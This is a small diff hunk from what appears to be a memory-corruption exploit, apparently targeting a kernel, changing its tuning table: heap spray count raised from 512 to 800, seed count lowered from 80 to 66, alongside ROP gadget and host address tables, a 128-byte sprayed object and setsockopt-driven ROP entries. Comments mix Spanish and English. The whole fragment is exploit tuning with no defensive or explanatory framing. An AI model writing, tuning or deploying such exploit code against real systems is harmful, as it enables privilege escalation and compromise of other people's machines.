@@ -47,12 +47,12 @@ const GADGETS = {
 const HOST = { page: 0x130000, free: 0x130730, last: 0x131000 };
 
 const TUNE = {
-  sprays:  512,   /* sube cobertura en pipe fallback */
+  sprays:  800,   /* sube cobertura en pipe fallback */
   object:  104,   /* sprayed object, falls into the 128 byte zone */
   window:  0x4000,
   entries: 420,
   stride:  0x90,
-  seed:    80,    /* más dup seeds antes del spray */
+  seed:    66,    /* más dup seeds antes del spray */
   spare:   32,    /* más descriptores de respaldo tras close */
   batch:   60,    /* setsockopt per rop entry */
   ceiling: 63,    /* how far up to look for a free unit */
